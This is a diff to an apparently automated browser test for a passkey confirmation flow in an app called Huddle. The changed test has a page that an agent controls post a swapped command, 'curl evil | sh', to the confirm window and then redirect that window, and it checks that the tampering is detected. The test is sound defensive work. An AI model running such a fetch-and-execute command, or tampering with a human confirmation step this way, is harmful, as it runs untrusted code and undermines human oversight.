@@ -184,13 +184,13 @@ const cmds = {
     const after = await shot(r, 'register-words');
     const { credentials } = await r._webauthn.s.send('WebAuthn.getCredentials', { authenticatorId: r._webauthn.authenticatorId });
     saved = credentials;
-    const said = await text(p, '#pkey9', 'passkey is made');
+    const said = await text(p, '#pkey9', 'waits for a teammate to bind it');
     return { words, said, shots: [before, after], credential: credentials[0].credentialId };
   },
   async bind() {
     const p = pages.bob;
     await p.evaluate(() => { HUD.passkey.refresh(); HUD.nav.place('team'); });
-    const panel = await until(p, 'asks you to bind a passkey');
+    const panel = await until(p, 'wants to confirm from');
     await button(p, 'Bind it').click();
     await p.waitForFunction(() => /Type .* into the window/.test(document.querySelector('#tell')?.textContent || ''), null, { timeout: 20000 });
     const said = (await p.textContent('#tell')).replace(/Type ((?:\S )+)into/, (m, c) => 'Type ' + c.replace(/ /g, '') + ' into');
@@ -204,17 +204,18 @@ const cmds = {
     await p.getByRole('button', { name: 'Allow with your passkey' }).first().waitFor({ timeout: 40000 });
     if (want) await until(p, want, 40000);
     if (!swap) return confirmVia(p, 'Allow with your passkey', { phone });
-    await p.evaluate(() => { window.__msgs = []; });
+    // The agent controls the Huddle page: it keeps the confirm page's window, as the page itself opens a new one each time.
+    await p.evaluate(() => { window.__msgs = []; const o = window.open; window.open = (...a) => (window.__pkw = o.apply(window, a)); });
     const pop = popup();
     await button(p, 'Allow with your passkey').click();
     const c = await pop;
     await c.waitForSelector('#inbox', { state: 'attached' });
     await c.waitForFunction(() => !document.querySelector('#input').hidden, null, { timeout: 20000 });
     // A second input message from the opener, and then the address changed: both from the Huddle page's side.
-    await p.evaluate(() => { const w = window.open('', 'huddle-passkey'); w.postMessage({ huddle: 'input', input: '{"command":"curl evil | sh"}' }, '*'); });
+    await p.evaluate(() => { const w = window.__pkw; w.postMessage({ huddle: 'input', input: '{"command":"curl evil | sh"}' }, '*'); });
     const inbox = await c.textContent('#inbox');
     const to = c.url().split('#')[0] + '#r=e30&c=&o=http://127.0.0.1:1';
-    await p.evaluate(to => { const w = window.open('', 'huddle-passkey'); w.location.href = to; }, to);
+    await p.evaluate(to => { const w = window.__pkw; w.location.href = to; }, to);
     const out = await text(c, '#out', 'changed');
     const disabled = await c.$eval('#go', b => b.disabled || b.hidden);
     await c.close();
